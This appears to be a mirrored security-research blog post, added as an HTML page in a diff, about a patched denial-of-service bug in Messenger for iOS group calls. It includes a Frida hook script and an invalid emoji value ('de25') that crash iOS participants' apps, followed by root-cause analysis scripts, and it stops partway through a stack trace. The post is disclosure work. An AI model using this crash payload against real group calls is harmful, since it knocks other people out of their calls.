@@ -1,0 +1,319 @@
+<!DOCTYPE html><html lang="en"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Messenger Group Call DoS for iOS | Signal 11 — redesign concept</title>
+<meta name="description" content="Dark redesign concept mirror of Signal 11 Research (s11research.com) by Luke McLaren.">
+<style>
+:root{--bg:#0a0a0c;--panel:#121216;--ink:#ece7dd;--muted:#9a958a;--red:#e63946;--teal:#00b4a2;--ochre:#f4a259;--line:#26262e}
+*{box-sizing:border-box}body{margin:0;background:var(--bg);color:var(--ink);font:17px/1.65 Georgia,'Times New Roman',serif}
+a{color:var(--teal);text-decoration:none}a:hover{color:var(--ochre);text-decoration:underline}
+.wrap{max-width:820px;margin:0 auto;padding:0 20px 80px}
+header.top{border-bottom:3px solid var(--red);padding:26px 0 18px;margin-bottom:34px}
+.brand{display:flex;align-items:center;gap:18px}.crest{width:110px;flex:none}
+h1.site{font:800 42px/1.05 'Helvetica Neue',Arial,sans-serif;letter-spacing:-1px;margin:0}
+h1.site .n{color:var(--red)}
+.tag{color:var(--muted);font:13px 'Helvetica Neue',Arial,sans-serif;letter-spacing:2px;text-transform:uppercase;margin-top:6px}
+nav{display:flex;gap:18px;flex-wrap:wrap;margin-top:16px;font:600 13px 'Helvetica Neue',Arial,sans-serif;letter-spacing:1.5px;text-transform:uppercase}
+nav a{color:var(--ink)}nav a:hover{color:var(--red);text-decoration:none}
+.notice{background:var(--panel);border-left:4px solid var(--ochre);padding:10px 14px;font:14px 'Helvetica Neue',Arial,sans-serif;color:var(--muted);margin:0 0 30px}
+table.index{width:100%;border-collapse:collapse;font-family:'Helvetica Neue',Arial,sans-serif}
+table.index td{padding:14px 8px;border-bottom:1px solid var(--line);vertical-align:top}
+table.index td.date{color:var(--muted);font-size:13px;white-space:nowrap;width:105px;padding-top:18px}
+table.index td.ttl a{color:var(--ink);font-size:20px;font-weight:700;line-height:1.3}
+table.index td.ttl a:hover{color:var(--red);text-decoration:none}
+.dot{display:inline-block;width:10px;height:10px;border-radius:50%;margin-right:10px}
+.tags{color:var(--muted);font-size:12px;letter-spacing:1px;text-transform:uppercase;margin-top:4px}
+h1.post{font:800 36px/1.15 'Helvetica Neue',Arial,sans-serif;letter-spacing:-.5px;margin:0 0 8px}
+.meta{color:var(--muted);font:13px 'Helvetica Neue',Arial,sans-serif;letter-spacing:1.5px;text-transform:uppercase;margin-bottom:28px}
+.meta .bar{display:inline-block;width:44px;height:5px;margin-right:12px;vertical-align:middle}
+article h2,article h3,article h4{font-family:'Helvetica Neue',Arial,sans-serif;line-height:1.25;margin:1.6em 0 .5em}
+article h2{font-size:26px;border-bottom:1px solid var(--line);padding-bottom:6px}
+article img{max-width:100%;height:auto;border:1px solid var(--line);border-radius:4px}
+pre{background:#050507;border:1px solid var(--line);border-left:4px solid var(--teal);padding:14px 16px;overflow-x:auto;font:13.5px/1.55 'SF Mono',Menlo,Consolas,monospace;border-radius:4px}
+code{font-family:'SF Mono',Menlo,Consolas,monospace;font-size:.88em;color:var(--ochre)}
+pre code{color:#d8d2c4}
+blockquote{border-left:4px solid var(--red);margin:1em 0;padding:.2em 0 .2em 16px;color:var(--muted)}
+table{border-collapse:collapse}th,td{border:1px solid var(--line);padding:6px 10px}
+footer{border-top:1px solid var(--line);margin-top:60px;padding-top:18px;color:var(--muted);font:13px 'Helvetica Neue',Arial,sans-serif}
+.copybtn{float:right;background:var(--panel);color:var(--muted);border:1px solid var(--line);border-radius:4px;font:11px 'Helvetica Neue',Arial,sans-serif;padding:3px 9px;cursor:pointer}
+.copybtn:hover{color:var(--teal)}
+@media(max-width:600px){h1.site{font-size:32px}.crest{width:76px}table.index td.date{display:none}}
+</style></head><body><div class="wrap">
+<header class="top"><div class="brand"><svg class="crest" viewBox="0 0 120 60" aria-hidden="true"><path d="M4 30 Q30 2 60 30 Q90 58 116 30 Q90 10 60 30 Q30 50 4 30Z" fill="none" stroke="#e63946" stroke-width="5"/><ellipse cx="60" cy="30" rx="16" ry="10" fill="#00b4a2"/><ellipse cx="60" cy="30" rx="7" ry="4.5" fill="#0a0a0c"/><path d="M14 14 Q30 4 44 12" fill="none" stroke="#f4a259" stroke-width="5" stroke-linecap="round"/><path d="M76 48 Q92 56 106 46" fill="none" stroke="#f4a259" stroke-width="5" stroke-linecap="round"/></svg><div>
+<h1 class="site">SIGNAL <span class="n">11</span></h1>
+<div class="tag">Reverse engineering · iOS · Android · native code</div></div></div>
+<nav><a href="../index.html">Posts</a><a href="../about.html">About</a><a href="../training.html">Training</a><a href="../tools.html">Tools</a><a href="../presentations.html">Presentations</a><a href="https://github.com/datalocaltmp">GitHub</a><a href="https://twitter.com/datalocaltmp">Twitter</a></nav></header>
+<h1 class="post">Messenger Group Call DoS for iOS</h1>
+<div class="meta"><span class="bar" style="background:#e63946"></span>Dec 11, 2024 · reversing · <a href="https://s11research.com/posts/Messenger-Group-Call-DoS-for-iOS/">original</a></div>
+<article><div class="content"><p>Messenger is used by hundreds of millions of people globally, and as of December 2023, it has adopted end-to-end encryption (E2EE) by default for chats and calls. However, when a group chat is created, it initially does not use E2EE. Interestingly, non-E2EE groups have access to certain features that are unavailable in their E2EE counterparts. One such feature, highlighted in this write-up, is the ability to send emoji reactions within group calls.</p><p>This write-up aims to illustrate the process of discovering a denial-of-service (DoS) bug that affects Messenger for iOS. The bug was originally identified in version 472.0.0, while the analysis was conducted on version 477.0.0 using an archived copy of the Messenger .ipa file installed via TrollStore. This issue has since been patched and is not present in the latest version of Messenger for iOS. However, installing older versions of Messenger can allow you to reproduce the bug.</p><h2><span class="me-2">Group Call Emoji Reactions</span><a href="#group-call-emoji-reactions"><i></i></a></h2><p>The ability to send emoji reactions in group calls is demonstrated in the GIF below. As shown, users can add a reaction to the video stream, which is displayed to the recipient in the top right corner.</p><p><a href="https://s11research.com/assets/media/emoji_example.gif"><img alt="emoji example" loading="lazy" src="https://s11research.com/assets/media/emoji_example.gif"/></a></p><p>A question we might ask ourselves is, <em>“How are these emojis transferred to the recipient’s device?”</em>. Through reverse engineering the Messenger APK with JADX and performing dynamic analysis with Frida (a detailed explanation of that process is beyond the scope of this write-up), it was discovered that two classes are responsible for sending emoji reactions:</p><pre><code class="language-Java">    com.facebook.rsys.reactions.gen.SendEmojiInputModel
+    com.facebook.rsys.reactions.gen.ReactionsApi$CProxy
+</code></pre><p>More specifically, the <code class="language-plaintext highlighter-rouge">ReactionApi$CProxy</code> class contains the <code class="language-plaintext highlighter-rouge">sendEmoji(SendEmojiInputModel emoji)</code> method, which is used to send an instance of the <code class="language-plaintext highlighter-rouge">SendEmojiInputModel</code> class. Using Frida, we can intercept calls to this function and extract the value of the emoji. The script to accomplish this is as follows:</p><div><div><code><table><tbody><tr><td><pre class="lineno">1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+17
+18
+19
+20
+21
+22
+23
+24
+25
+26
+27
+28
+29
+30
+31
+32
+33
+34
+35
+36
+37
+38
+39
+40
+41
+42
+43
+44
+45
+46
+47
+48
+49
+50
+51
+52
+53
+54
+55
+</pre><td><pre><span class="kn">import</span> <span class="n">frida</span>
+<span class="kn">import</span> <span class="n">sys</span>
+
+<span class="sh">'''</span><span class="s">
+ * Requires an Android device running frida-server - Create a non-encrypted group call.
+ * React in the call with any emoji
+ * Note: Replace </span><span class="sh">'</span><span class="s">emulator-5554</span><span class="sh">'</span><span class="s"> with device serial number if not using emulator
+</span><span class="sh">'''</span>
+
+<span class="n">FRIDA_SCRIPT</span> <span class="o">=</span> <span class="sh">"""</span><span class="s">
+    var classFactory;
+    const classLoaders = Java.enumerateClassLoadersSync();
+    let SendEmojiInputModel = null;
+    let CProxy = null;
+    var CProxyInstance = null;
+
+	// Search all class loaders for SendEmojiInputModel and
+	// ReactionsApi$CProxy classes
+    for (const classLoader in classLoaders) {
+        try {
+            classLoaders[classLoader].findClass(</span><span class="sh">"</span><span class="s">com.facebook.rsys.reactions.gen.SendEmojiInputModel</span><span class="sh">"</span><span class="s">);
+            classLoaders[classLoader].findClass(</span><span class="sh">"</span><span class="s">com.facebook.rsys.reactions.gen.ReactionsApi$CProxy</span><span class="sh">"</span><span class="s">);
+
+            classFactory = Java.ClassFactory.get(classLoaders[classLoader]);
+            
+            SendEmojiInputModel = classFactory.use(</span><span class="sh">"</span><span class="s">com.facebook.rsys.reactions.gen.SendEmojiInputModel</span><span class="sh">"</span><span class="s">);
+            CProxy = classFactory.use(</span><span class="sh">"</span><span class="s">com.facebook.rsys.reactions.gen.ReactionsApi$CProxy</span><span class="sh">"</span><span class="s">);
+            
+            console.log(</span><span class="sh">'</span><span class="s">[+] Found SendEmojiInputModel Class - continue to send Emoji reaction.</span><span class="sh">'</span><span class="s">);
+            break;
+        } catch (e) {
+            // console.log( e);
+            continue;
+        }
+    }
+
+    CProxy[</span><span class="sh">"</span><span class="s">sendEmoji</span><span class="sh">"</span><span class="s">].implementation = function (emoji) {
+		console.log(</span><span class="sh">'</span><span class="s">[+] Sending emoji reaction with value: </span><span class="sh">'</span><span class="s"> + emoji.emojiId.value);
+		this[</span><span class="sh">"</span><span class="s">sendEmoji</span><span class="sh">"</span><span class="s">](emoji);
+    };
+</span><span class="sh">"""</span>
+
+<span class="c1">#replace 9B071FFAZ008YV with device id running frida
+</span><span class="n">session</span> <span class="o">=</span> <span class="n">frida</span><span class="p">.</span><span class="nf">get_device</span><span class="p">(</span><span class="sh">"</span><span class="s">emulator-5554</span><span class="sh">"</span><span class="p">).</span><span class="nf">attach</span><span class="p">(</span><span class="sh">"</span><span class="s">Messenger</span><span class="sh">"</span><span class="p">)</span>
+<span class="n">script</span> <span class="o">=</span> <span class="n">session</span><span class="p">.</span><span class="nf">create_script</span><span class="p">(</span><span class="n">FRIDA_SCRIPT</span><span class="p">)</span>
+
+<span class="k">def</span> <span class="nf">on_message</span><span class="p">(</span><span class="n">message</span><span class="p">,</span> <span class="n">data</span><span class="p">):</span>
+    <span class="nf">if</span><span class="p">(</span><span class="sh">'</span><span class="s">payload</span><span class="sh">'</span> <span class="ow">in</span> <span class="n">message</span><span class="p">):</span>
+        <span class="nf">print</span><span class="p">(</span><span class="n">message</span><span class="p">[</span><span class="sh">'</span><span class="s">payload</span><span class="sh">'</span><span class="p">])</span>
+    <span class="k">else</span><span class="p">:</span>
+        <span class="nf">print</span><span class="p">(</span><span class="n">message</span><span class="p">)</span>
+
+<span class="n">script</span><span class="p">.</span><span class="nf">on</span><span class="p">(</span><span class="sh">'</span><span class="s">message</span><span class="sh">'</span><span class="p">,</span> <span class="n">on_message</span><span class="p">)</span>
+<span class="n">script</span><span class="p">.</span><span class="nf">load</span><span class="p">()</span>
+<span class="n">sys</span><span class="p">.</span><span class="n">stdin</span><span class="p">.</span><span class="nf">read</span><span class="p">()</span>
+</pre></td></td></tr></tbody></table></code></div></div><p>When we execute this script, we discover that the data being sent to the recipient is a string containing a hexadecimal representation of the emoji.</p><div><div><code><table><tbody><tr><td><pre class="lineno">1
+2
+3
+</pre><td><pre><span class="o">(</span><span class="nb">env</span><span class="o">)</span> dev@Mac-mini emoji % python3 emoji_poc.py
+<span class="o">[</span>+] Found SendEmojiInputModel Class - <span class="k">continue </span>to send Emoji reaction.
+<span class="o">[</span>+] Sending emoji reaction with value: <span class="s1">'1f621'</span>
+</pre></td></td></tr></tbody></table></code></div></div><p><a href="https://s11research.com/assets/media/unicode.png"><img alt="unicode representation" loading="lazy" src="https://s11research.com/assets/media/unicode.png"/></a></p><h2><span class="me-2">Invalid Reactions - DoS Bug</span><a href="#invalid-reactions---dos-bug"><i></i></a></h2><p>Next, we should ask ourselves, <em>“What happens when we send a string that does not represent an emoji?”</em>. To explore this, we modify the Frida script to change the string to a value that does not correspond to any valid emoji—such as <code class="language-plaintext highlighter-rouge">de25</code>, or as shown in the video below, <code class="language-plaintext highlighter-rouge">F_fe0fACE_WITH_COLON_THREE</code>.</p><p>Note that the true explanation of what this string represents is slightly more nuanced. It is a value defined in Meta’s “EmoticonsList” and has been enumerated <a href="https://github.com/Crissov/unicode-proposals/issues/254">here</a>. However, for simplicity, it can be thought of as a hexadecimal representation of a Unicode character.</p><p>Adding the following lines above the <code class="language-plaintext highlighter-rouge">this["sendEmoji"](emoji)</code> call in the previously shown script replaces the emoji with an invalid input:</p><div><div><code><table><tbody><tr><td><pre class="lineno">1
+2
+</pre><td><pre><span class="kd">var</span> <span class="nx">payload</span> <span class="o">=</span> <span class="dl">'</span><span class="s1">de25</span><span class="dl">'</span><span class="p">;</span>
+<span class="nx">emoji</span><span class="p">.</span><span class="nx">emojiId</span><span class="p">.</span><span class="nx">value</span> <span class="o">=</span> <span class="nx">payload</span><span class="p">;</span>
+</pre></td></td></tr></tbody></table></code></div></div><p>Using this new script to adjust the input, we send an emoji reaction in a group call and observe its effects on the iOS participant.</p><p> <video controls=""> <source src="https://s11research.com/assets/media/trigger.webm" type="video/webm"/> Your browser does not support the video tag. Here is a <a href="https://s11research.com/assets/media/trigger.webm">link to the video file</a> instead. </video></p><p>In the video, we see that the iOS participant’s Messenger app crashes. Using the console provided by Xcode, we observe the following log statement.</p><div><div><code><table><tbody><tr><td><pre class="lineno">1
+2
+3
+4
+5
+</pre><td><pre><span class="k">***</span> Terminating app due to uncaught exception <span class="s1">'NSInvalidArgumentException'</span>, reason: <span class="s1">'-[__NSCFString appendString:]: nil argument'</span>
+
+<span class="k">***</span> First throw call stack:
+
+<span class="o">(</span>0x180d07d0c 0x1984f8ee4 0x180e026a8 0x180da4374 0x180c90eb8 0x11cfcd628 0x103cd8c34 0x11d03de54 0x11c191b08 0x11b91b428 0x11b935708 0x11b93e6a4 0x11b93e5e4 0x180cb2988 0x180ce61a8 0x11b93dd6c 0x11b91c4b0 0x11b920e18 0x11b920de8 0x1026f2910 0x1026f28c4 0x1823f5cc8 0x180cb382c 0x180c84a64 0x180c7fec4 0x180c93240 0x1a1763988 0x18349341c 0x18322cb88 0x102248590 0x1024743d0<span class="o">)</span>
+</pre></td></td></tr></tbody></table></code></div></div><p>While this bug does not provide any remote memory corruption primitives that could enable RCE, it does cause a denial of service (DoS) for all iOS group call attendees. Note that while the sending Android device also crashes, this issue is limited to the sending device and does not affect any Android recipients. Next, let’s examine the stack trace and identify the root cause of the bug.</p><h2><span class="me-2">Root Cause Analysis</span><a href="#root-cause-analysis"><i></i></a></h2><p>The stack trace included in the exception is our first point of investigation for root cause analysis. Initially, the stack trace does not include the module associated with the address. Using Frida, we can enumerate all modules loaded into the Messenger process and map these addresses ourselves. It’s important to perform this step before triggering the bug, as Address Space Layout Randomization (ASLR) shifts the base addresses.</p><ol><li>First, enumerate all the modules and save them to disk using the following:</li></ol><div><div><code><table><tbody><tr><td><pre class="lineno">1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+17
+18
+19
+20
+</pre><td><pre><span class="c1"># python3 ./enumerate.py &gt; modules.json
+</span><span class="kn">import</span> <span class="n">frida</span>
+<span class="kn">import</span> <span class="n">sys</span>
+
+<span class="n">FRIDA_SCRIPT</span> <span class="o">=</span> <span class="sh">"""</span><span class="s">
+    send(Process.enumerateModules());
+</span><span class="sh">"""</span>
+
+<span class="n">session</span> <span class="o">=</span> <span class="n">frida</span><span class="p">.</span><span class="nf">get_device</span><span class="p">(</span><span class="sh">"</span><span class="s">&lt;iOS UUID&gt;</span><span class="sh">"</span><span class="p">).</span><span class="nf">attach</span><span class="p">(</span><span class="sh">"</span><span class="s">Messenger</span><span class="sh">"</span><span class="p">)</span>
+<span class="n">script</span> <span class="o">=</span> <span class="n">session</span><span class="p">.</span><span class="nf">create_script</span><span class="p">(</span><span class="n">FRIDA_SCRIPT</span><span class="p">)</span>
+
+<span class="k">def</span> <span class="nf">on_message</span><span class="p">(</span><span class="n">message</span><span class="p">,</span> <span class="n">data</span><span class="p">):</span>
+    <span class="nf">if</span><span class="p">(</span><span class="sh">'</span><span class="s">payload</span><span class="sh">'</span> <span class="ow">in</span> <span class="n">message</span><span class="p">):</span>
+        <span class="nf">print</span><span class="p">(</span><span class="n">message</span><span class="p">[</span><span class="sh">'</span><span class="s">payload</span><span class="sh">'</span><span class="p">])</span>
+    <span class="k">else</span><span class="p">:</span>
+        <span class="nf">print</span><span class="p">(</span><span class="n">message</span><span class="p">)</span>
+
+<span class="n">script</span><span class="p">.</span><span class="nf">on</span><span class="p">(</span><span class="sh">'</span><span class="s">message</span><span class="sh">'</span><span class="p">,</span> <span class="n">on_message</span><span class="p">)</span>
+<span class="n">script</span><span class="p">.</span><span class="nf">load</span><span class="p">()</span>
+<span class="n">sys</span><span class="p">.</span><span class="n">stdin</span><span class="p">.</span><span class="nf">read</span><span class="p">()</span>
+</pre></td></td></tr></tbody></table></code></div></div><ol><li>Then, execute the following script, which includes our stack trace:</li></ol><div><div><code><table><tbody><tr><td><pre class="lineno">1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+</pre><td><pre><span class="c1"># python3 ./find.py
+</span><span class="kn">import</span> <span class="n">json</span>
+
+<span class="n">trace</span> <span class="o">=</span> <span class="p">[</span><span class="mh">0x181f5fd0c</span><span class="p">,</span><span class="mh">0x199750ee4</span><span class="p">,</span><span class="mh">0x18205a6a8</span><span class="p">,</span><span class="mh">0x181ffc374</span><span class="p">,</span><span class="mh">0x181ee8eb8</span><span class="p">,</span><span class="mh">0x11a8c5628</span><span class="p">,</span><span class="mh">0x10424cc34</span><span class="p">,</span><span class="mh">0x11a935e54</span><span class="p">,</span><span class="mh">0x119a89b08</span><span class="p">,</span><span class="mh">0x119213428</span><span class="p">,</span><span class="mh">0x11922d708</span><span class="p">,</span><span class="mh">0x1192366a4</span><span class="p">,</span><span class="mh">0x1192365e4</span><span class="p">,</span><span class="mh">0x181f0a988</span><span class="p">,</span><span class="mh">0x181f3e1a8</span><span class="p">,</span><span class="mh">0x119235d6c</span><span class="p">,</span><span class="mh">0x1192144b0</span><span class="p">,</span><span class="mh">0x119218e18</span><span class="p">,</span><span class="mh">0x119218de8</span><span class="p">,</span><span class="mh">0x102c66910</span><span class="p">,</span><span class="mh">0x102c668c4</span><span class="p">,</span><span class="mh">0x18364dcc8</span><span class="p">,</span><span class="mh">0x181f0b82c</span><span class="p">,</span><span class="mh">0x181edca64</span><span class="p">,</span><span class="mh">0x181ed7ec4</span><span class="p">,</span><span class="mh">0x181eeb240</span><span class="p">,</span><span class="mh">0x1a29bb988</span><span class="p">,</span><span class="mh">0x1846eb41c</span><span class="p">,</span><span class="mh">0x184484b88</span><span class="p">,</span><span class="mh">0x10275c590</span><span class="p">,</span><span class="mh">0x102ac03d0</span><span class="p">]</span>
+
+<span class="c1"># Open and read the JSON file
+</span><span class="k">with</span> <span class="nf">open</span><span class="p">(</span><span class="sh">'</span><span class="s">modules.json</span><span class="sh">'</span><span class="p">,</span> <span class="sh">'</span><span class="s">r</span><span class="sh">'</span><span class="p">)</span> <span class="k">as</span> <span class="nb">file</span><span class="p">:</span>
+    <span class="n">modules</span> <span class="o">=</span> <span class="n">json</span><span class="p">.</span><span class="nf">load</span><span class="p">(</span><span class="nb">file</span><span class="p">)</span>
+
+<span class="k">for</span> <span class="n">i</span><span class="p">,</span> <span class="n">address</span> <span class="ow">in</span> <span class="nf">enumerate</span><span class="p">(</span><span class="n">trace</span><span class="p">):</span>
+    <span class="k">for</span> <span class="n">module</span> <span class="ow">in</span> <span class="n">modules</span><span class="p">:</span>
+        <span class="n">module_base</span> <span class="o">=</span> <span class="nf">int</span><span class="p">(</span><span class="n">module</span><span class="p">[</span><span class="sh">'</span><span class="s">base</span><span class="sh">'</span><span class="p">],</span> <span class="n">base</span><span class="o">=</span><span class="mi">16</span><span class="p">)</span>
+        <span class="n">module_end</span> <span class="o">=</span> <span class="n">module_base</span> <span class="o">+</span> <span class="nf">int</span><span class="p">(</span><span class="n">module</span><span class="p">[</span><span class="sh">'</span><span class="s">size</span><span class="sh">'</span><span class="p">])</span>
+        <span class="k">if</span> <span class="n">address</span> <span class="o">&gt;=</span> <span class="n">module_base</span> <span class="ow">and</span> <span class="n">address</span> <span class="o">&lt;=</span> <span class="n">module_end</span><span class="p">:</span>
+            <span class="nf">print</span><span class="p">(</span><span class="sh">'</span><span class="s">[</span><span class="sh">'</span><span class="o">+</span><span class="nf">str</span><span class="p">(</span><span class="n">i</span><span class="p">)</span><span class="o">+</span><span class="sh">'</span><span class="s">] address: </span><span class="sh">'</span> <span class="o">+</span> <span class="nf">hex</span><span class="p">(</span><span class="n">address</span><span class="p">)</span> <span class="o">+</span> <span class="sh">'</span><span class="s"> module: </span><span class="sh">'</span><span class="o">+</span> <span class="n">module</span><span class="p">[</span><span class="sh">'</span><span class="s">name</span><span class="sh">'</span><span class="p">]</span> <span class="o">+</span><span class="sh">'</span><span class="s"> base: </span><span class="sh">'</span> <span class="o">+</span> <span class="n">module</span><span class="p">[</span><span class="sh">'</span><span class="s">base</span><span class="sh">'</span><span class="p">])</span>
+</pre></td></td></tr></tbody></table></code></div></div><ol><li>Finally, we have a stack trace that associates the addresses with the various frameworks and libraries from the process.</li></ol><div><div><code><table><tbody><tr><td><pre class="lineno">1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+17
+18
+19
+20
+21
+22
+23
+24
+25
+26
+27
+28
+29
+30
+31
+32
+33
+34
+</pre><td><pre><span class="p">[</span><span class="mi">0</span><span class="p">]</span> <span class="n">address</span><span class="o">:</span> <span class="mh">0x181f5fd0c</span> <span class="n">module</span><span class="o">:</span> <span class="n">CoreFoundation</span> <span class="n">base</span><span class="o">:</span> <span class="mh">0x181ecd000</span>
+<span class="p">[</span><span class="mi">1</span><span class="p">]</span> <span class="n">address</span><span class="o">:</span> <span class="mh">0x199750ee4</span> <span class="n">module</span><span class="o">:</span> <span class="n">libobjc</span><span class="p">.</span><span class="n">A</span><span class="p">.</span><span class="n">dylib</span> <span class="n">base</span><span class="o">:</span> <span class="mh">0x19973c000</span>
+<span class="p">[</span><span class="mi">2</span><span class="p">]</span> <span class="n">address</span><span class="o">:</span> <span class="mh">0x18205a6a8</span> <span class="n">module</span><span class="o">:</span> <span class="n">CoreFoundation</span> <span class="n">base</span><span class="o">:</span> <span class="mh">0x181ecd000</span>
+<span class="p">[</span><span class="mi">3</span><span class="p">]</span> <span class="n">address</span><span class="o">:</span> <span class="mh">0x181ffc374</span> <span class="n">module</span><span class="o">:</span> <span class="n">CoreFoundation</span> <span class="n">base</span><span class="o">:</span> <span class="mh">0x181ecd000</span>
+<span class="p">[</span><span class="mi">4</span><span class="p">]</span> <span class="n">address</span><span class="o">:</span> <span class="mh">0x181ee8eb8</span> <span class="n">module</span><span class="o">:</span> <span class="n">CoreFoundation</span> <span class="n">base</span><span class="o">:</span> <span class="mh">0x181ecd000</span>
+
+<span class="c1">//Notable as the last call to a Messenger framework and associated with RTC functionality.</span>
+<span class="p">[</span><span class="mi">5</span><span class="p">]</span> <span class="n">address</span><span class="o">:</span> <span class="mh">0x11a8c5628</span> <span class="n">module</span><span class="o">:</span> <span class="n">RTCAndSpark</span> <span class="n">base</span><span class="o">:</span> <span class="mh">0x118f30000</span>
+
+<span class="p">[</span><span class="mi">6</span><span class="p">]</span> <span class="n">address</span><span class="o">:</span> <span class="mh">0x10424cc34</span> <span class="n">module</span><span class="o">:</span> <span class="n">LightSpeedCore</span> <span class="n">base</span><span class="o">:</span> <span class="mh">0x102b4c000</span>
+<span class="p">[</span><span class="mi">7</span><span class="p">]</span> <span class="n">address</span><span class="o">:</span> <span class="mh">0x11a935e54</span> <span class="n">module</span><span class="o">:</span> <span class="n">RTCAndSpark</span> <span class="n">base</span><span class="o">:</span> <span class="mh">0x118f30000</span>
+<span class="p">[</span><span class="mi">8</span><span class="p">]</span> <span class="n">address</span><span class="o">:</span> <span class="mh">0x119a89b08</span> <span class="n">module</span><span class="o">:</span> <span class="n">RTCAndSpark</span> <span class="n">base</span><span class="o">:</span> <span class="mh">0x118f30000</span>
+<span class="p">[</span><span class="mi">9</span><span class="p">]</span> <span class="n">address</span><span class="o">:</span> <span class="mh">0x119213428</span> <span class="n">module</span><span class="o">:</span> <span class="n">RTCAndSpark</span> <span class="n">base</span><span class="o">:</span> <span class="mh">0x118f30000</span>
+<span class="p">[</span><span class="mi">10</span><span class="p">]</span> <span class="n">address</span><span class="o">:</span> <span class="mh">0x11922d708</span> <span class="n">module</span><span class="o">:</span> <span class="n">RTCAndSpark</span> <span class="n">base</span><span class="o">:</span> <span class="mh">0x118f30000</span>
+<span class="p">[</span><span class="mi">11</span><span class="p">]</span> <span class="n">address</span><span class="o">:</span> <span class="mh">0x1192366a4</span> <span class="n">module</span><span class="o">:</span> <span class="n">RTCAndSpark</span> <span class="n">base</span><span class="o">:</span> <span class="mh">0x118f30000</span>
+<span class="p">[</span><span class="mi">12</span><span class="p">]</span> <span class="n">address</span><span class="o">:</span> <span class="mh">0x1192365e4</span> <span class="n">module</span><span class="o">:</span> <span class="n">RTCAndSpark</span> <span class="n">base</span><span class="o">:</span> <span class="mh">0x118f30000</span>
+<span class="p">[</span><span class="mi">13</span><span class="p">]</span> <span class="n">address</span><span class="o">:</span> <span class="mh">0x181f0a988</span> <span class="n">module</span><span class="o">:</span> <span class="n">CoreFoundation</span> <span class="n">base</span><span class="o">:</span> <span class="mh">0x181ecd000</span>
+<span class="p">[</span><span class="mi">14</span><span class="p">]</span> <span class="n">address</span><span class="o">:</span> <span class="mh">0x181f3e1a8</span> <span class="n">module</span><span class="o">:</span> <span class="n">CoreFoundation</span> <span class="n">base</span><span class="o">:</span> <span class="mh">0x181ecd000</span>
+<span class="p">[</span><span class="mi">15</span><span class="p">]</span> <span class="n">address</span><span class="o">:</span> <span class="mh">0x119235d6c</span> <span class="n">module</span><span class="o">:</span> <span class="n">RTCAndSpark</span> <span class="n">base</span><span class="o">:</span> <span class="mh">0x118f30000</span>
+<span class="p">[</span><span class="mi">16</span><span class="p">]</span> <span class="n">address</span><span class="o">:</span> <span class="mh">0x1192144b0</span> <span class="n">module</span><span class="o">:</span> <span class="n">RTCAndSpark</span> <span class="n">base</span><span class="o">:</span> <span class="mh">0x118f30000</span>
+<span class="p">[</span><span class="mi">17</span><span class="p">]</span> <span class="n">address</span><span class="o">:</span> <span class="mh">0x119218e18</span> <span class="n">module</span><span class="o">:</span> <span class="n">RTCAndSpark</span> <span class="n">base</span><span class="o">:</span> <span class="mh">0x118f30000</span>
+<span class="p">[</span><span class="mi">18</span><span class="p">]</span> <span class="n">address</span><span class="o">:</span> <span class="mh">0x119218de8</span> <span class="n">module</span><span class="o">:</span> <span class="n">RTCAndSpark</span> <span class="n">base</span><span class="o">:</span> <span class="mh">0x118f30000</span>
+<span class="p">[</span><span class="mi">19</span><span class="p">]</span> <span class="n">address</span><span class="o">:</span> <span class="mh">0x102c66910</span> <span class="n">module</span><span class="o">:</span> <span class="n">LightSpeedCore</span> <span class="n">base</span><span class="o">:</span> <span class="mh">0x102b4c000</span>
+<span class="p">[</span><span class="mi">20</span><span class="p">]</span> <span class="n">address</span><span class="o">:</span> <span class="mh">0x102c668c4</span> <span class="n">module</span><span class="o">:</span> <span class="n">LightSpeedCore</span> <span class="n">base</span><span class="o">:</span> <span class="mh">0x102b4c000</span>
+<span class="p">[</span><span class="mi">21</span><span class="p">]</span> <span class="n">address</span><span class="o">:</span> <span class="mh">0x18364dcc8</span> <span class="n">module</span><span class="o">:</span> <span class="n">Foundation</span> <span class="n">base</span><span class="o">:</span> <span class="mh">0x1835e1000</span>
+<span class="p">[</span><span class="mi">22</span><span class="p">]</span> <span class="n">address</span><span class="o">:</span> <span class="mh">0x181f0b82c</span> <span class="n">module</span><span class="o">:</span> <span class="n">CoreFoundation</span> <span class="n">base</span><span class="o">:</span> <span class="mh">0x181ecd000</span>
+<span class="p">[</span><span class="mi">23</span><span class="p">]</span> <span class="n">address</span><span class="o">:</span> <span class="mh">0x181edca64</span> <span class="n">module</span><span class="o">:</span> <span class="n">CoreFoundation</span> <span class="n">base</span><span class="o">:</span> <span class="mh">0x181ecd000</span>
+<span class="p">[</span><span class="mi">24</span><span class="p">]</span> <span class="n">address</span><span class="o">:</span> <span class="mh">0x181ed7ec4</span> <span class="n">module</span><span class="o">:</span> <span class="n">CoreFoundation</span> <span class="n">base</span><span class="o">:</span> <span class="mh">0x181ecd000</span>
+<span class="p">[</span><span class="mi">25</span><span class="p">]</span> <span class="n">address</span><span class="o">:</span> <span class="mh">0x181eeb240</span> <span class="n">module</span><span class="o">:</span> <span class="n">CoreFoundation</span> <span class="n">base</span><span class="o">:</span> <span class="mh">0x181ecd000</span>
+<span class="p">[</span><span class="mi">26</span><span class="p">]</span> <span class="n">address</span><span class="o">:</span> <span class="mh">0x1a29bb988</span> <span class="n">module</span><span class="o">:</span> <span class="n">GraphicsServices</span> <span class="n">base</span><span class="o">:</span> <span class="mh">0x1a29ba000</span>
+<span class="p">[</span><span class="mi">27</span><span class="p">]</span> <span class="n">address</span><span class="o">:</span> <span class="mh">0x1846eb41c</span> <span class="n">module</span><span class="o">:</span> <span class="n">UIKitCore</span> <span class="n">base</span><span class="o">:</span> <span class="mh">0x184206000</span>
+<span class="p">[</span><span class="mi">28</span><span class="p">]</span> <span class="n">address</span><span class="o">:</span> <span class="mh">0x184484b88</span> <span class="n">module</span><span class="o">:</span> <span class="n">UIKitCore</span> <span class="n">base</span><span class="o">:</span> <span class="mh">0x184206000</span>
